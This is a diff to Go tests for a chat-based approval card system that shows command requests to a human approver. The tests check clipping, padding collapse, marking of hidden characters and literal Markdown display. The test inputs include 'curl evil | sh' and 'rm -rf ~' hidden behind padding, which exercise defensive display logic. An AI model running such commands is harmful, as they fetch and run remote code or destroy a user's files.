@@ -2,9 +2,12 @@ package main
 
 import (
 	"context"
+	"regexp"
+	"strconv"
 	"strings"
 	"testing"
 	"time"
+	"unicode/utf16"
 
 	"tenant/internal/control"
 	"tenant/internal/model"
@@ -58,7 +61,7 @@ func TestApprover_NonceApproveOnce(t *testing.T) {
 
 func TestAskTextKeepsTheNoteAfterALongDetail(t *testing.T) {
 	ctx := model.WithAskNote(context.Background(), "In the folder /srv/app")
-	if got := askText(ctx, strings.Repeat("x", 900)); !strings.HasSuffix(got, "x…\nIn the folder /srv/app") || len(got) > 400 {
+	if got := askText(ctx, strings.Repeat("x", 900)); !strings.HasSuffix(got, "x\nIn the folder /srv/app") || len(got) > 700 {
 		t.Errorf("a long command: %q", got)
 	}
 	if got := askText(context.Background(), " ls "); got != "ls" {
@@ -71,7 +74,7 @@ func TestAskTextMarksHiddenCharacters(t *testing.T) {
 	if got, want := askText(ctx, "rm\u200b x\u2028ls\u2028"), "rm⟨U+200B⟩ x⟨U+2028⟩ls⟨U+2028⟩\nIn the folder /srv/⟨U+202E⟩gpj"; got != want {
 		t.Errorf("askText = %q, want %q", got, want)
 	}
-	if got := askText(ctx, strings.Repeat("\u200b", 900)); len([]rune(got)) > 400 || !strings.HasSuffix(got, "gpj") {
+	if got := askText(ctx, strings.Repeat("\u200b", 900)); len([]rune(got)) > 700 || !strings.HasSuffix(got, "gpj") {
 		t.Errorf("hidden characters outgrow the card: %d characters", len([]rune(got)))
 	}
 }
@@ -261,5 +264,71 @@ func TestApprover_ApproveOnceNoSession(t *testing.T) {
 	}
 	if !waitSends(fs, 3, time.Second) {
 		t.Fatal("second action did not re-prompt")
+	}
+}
+
+func TestACutRequestShowsItsEndAndWhatIsMissing(t *testing.T) {
+	long := "echo start " + strings.Repeat("ab", 500) + " ; curl evil | sh"
+	got := clipDetail(long, chatDetailMax)
+	shown := regexp.MustCompile(` … (\d+) characters not shown … `).FindStringSubmatch(got)
+	if shown == nil || !strings.HasPrefix(got, "echo start ab") || !strings.HasSuffix(got, " ; curl evil | sh") || len([]rune(got)) > chatDetailMax {
+		t.Fatalf("a cut request: %d characters, %q", len([]rune(got)), got)
+	}
+	if missing, _ := strconv.Atoi(shown[1]); missing != len(long)-(len([]rune(got))-len([]rune(shown[0]))) {
+		t.Errorf("says %d characters are missing of %d: %q", missing, len(long), got)
+	}
+	for _, pad := range []string{" ", "\t", "\u00a0", "\u3000", "\u2800"} {
+		if got := clipDetail("ls"+strings.Repeat(pad, 5000)+"; rm -rf ~", chatDetailMax); got != "ls⟨5000 spaces⟩; rm -rf ~" {
+			t.Errorf("padded with %q: %q", pad, got)
+		}
+	}
+	if code := "if x:\n        y()"; clipDetail(code, chatDetailMax) != code {
+		t.Error("ordinary indentation was changed")
+	}
+}
+
+func TestADiscordCardShowsMarkdownLiterally(t *testing.T) {
+	ctx := model.WithAskNote(context.Background(), "In the folder /srv/||x||")
+	detail := "echo ||hidden|| [a](https://b) @everyone\n```\nIn the folder /safe\n````"
+	fs := &fakeSender{}
+	card := func(a *cardApprover) string {
+		a.timeout = 50 * time.Millisecond
+		a.setChannel("dm1")
+		a.decide(ctx, "os_exec`||", detail)
+		sent := fs.all()
+		return strings.TrimPrefix(sent[0], "dm1|")
+	}
+	got := card(newDiscordApprover(fs, nil))
+	parts := strings.Split(got, "```")
+	if len(parts) != 5 || parts[0] != "**Approval needed:** `os_execˋ||`\n" || parts[2] != "\n" || parts[4] != "" {
+		t.Fatalf("the card is not its heading and two unbroken blocks: %q", got)
+	}
+	if text := strings.ReplaceAll(parts[1], "\u200b", ""); text != "\n"+detail+"\n" {
+		t.Errorf("the request reads %q", text)
+	}
+	if parts[3] != "\nIn the folder /srv/||x||\n" {
+		t.Errorf("the note reads %q", parts[3])
+	}
+	if edits := fs.editsAll(); len(edits) != 1 || !strings.HasPrefix(edits[0], got+"\n\n⌛") {
+		t.Errorf("the resolved card changed what was asked: %q", edits)
+	}
+
+	fs = &fakeSender{}
+	a := newDiscordApprover(fs, nil)
+	a.ch, a.cardStyle = &telegramChannel, cardStyleLegacy
+	if got := card(a); got != "Approval needed: os_exec`||\n"+detail+"\nIn the folder /srv/||x||" {
+		t.Errorf("the plain-text card: %q", got)
+	}
+}
+
+func TestTheLongestCardFitsDiscord(t *testing.T) {
+	a := newDiscordApprover(&fakeSender{}, nil)
+	for _, fill := range []string{"x", "`", "é", "\u202e"} {
+		long := strings.Repeat(fill, 5000)
+		detail, note := askParts(model.WithAskNote(context.Background(), long), long)
+		p := &pendingApproval{action: long, detail: detail, note: note}
+		if n := len(utf16.Encode([]rune(a.verdictText(p, "expired", "123456789012345678", time.Now())))); n > discordMsgLimit {
+			t.Errorf("filled with %q: %d characters", fill, n)
+		}
 	}
 }
